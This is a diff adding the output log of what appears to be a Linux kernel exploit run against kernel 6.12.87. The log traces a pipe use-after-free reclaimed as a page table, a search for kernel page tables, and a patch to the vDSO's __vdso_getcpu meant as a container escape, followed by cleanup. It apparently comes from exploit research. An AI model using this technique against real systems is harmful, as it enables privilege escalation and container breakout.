@@ -1,0 +1,29 @@
+[*] target kernel: 6.12.87, 4-level paging
+[*] caller context: kernel
+[*] PIPE-UAF: leaf PT freed + reclaimed as a leaf PTE table
+[*] reclaimed leaf PT: first present entry pte[0]=0x8000000008c3a067 (flags=0x67, nx=1)
+[*] paging: 4-level
+[*] D0 anchor pfn=0x8c3a (from reclaimed VR data page ent[0])
+[*] searching SMP trampoline PML4 in phys [0x80000, 0x9f000)...
+[*]   candidate @phys 0x9c000: PML5[511]=0x2c36067 -> level4 0x2c36000 (validating)
+[*]   validated: this is the SMP trampoline -> level4_kernel_pgt
+[*] level4_kernel_pgt(phys)=0x2c36000 validated (attempts=1 forges=125)
+[*] leaf_pt_phys=0x128d1000 (zero-seed: itp=0x2c32000 vmemmap=0xffffea0000000000 forges=125)
+[*] self-map OK: VR[165] aliases leaf_pt (leaf_pte[0]=0x8000000008c3a067 ent[0]=0x8000000008c3a067)
+[*] win_selfref pool = slots 173..504
+[*] vDSO base=0x7f8482ce8000 __vdso_getcpu=0xed0
+[*] vDSO base=0x7f8482ce8000 __vdso_time=0xe30
+[*] vDSO base=0x7f8482ce8000 __vdso_gettimeofday=0xe20
+[*] vDSO base=0x7f8482ce8000 __vdso_clock_gettime=0xe60
+[*] vDSO: relocating to 0x7f84003fe000 (controlled leaf-PT slot 510)
+[*] vDSO: controlled PTE[510]=0x2542025 present=1 rw=0
+[*] vDSO: flipped R/W bit -> PTE[510]=0x2542027
+[*] vDSO: controlled PTE[511]=0x2543025 present=1 rw=0
+[*] vDSO: flipped R/W bit -> PTE[511]=0x2543027
+[*] vDSO: __vdso_getcpu entry patched with jmp -> cave 0x1a20
+[*] vDSO: waiting up to 10s for a privileged process to call __vdso_getcpu...
+[-] vDSO escape did not observe the proof file (if in a container, check the host root)
+[*] vDSO escape: proof file not visible from this namespace (expected in a container: check the host root)
+[*] vDSO: original entry bytes restored
+[*] cleanup: leaf PT page @phys 0x7e2a3440 _refcount 1 -> 2
+[*] cleanup: leaf PT PTEs restored (real 0..30, rest zeroed); self-map down
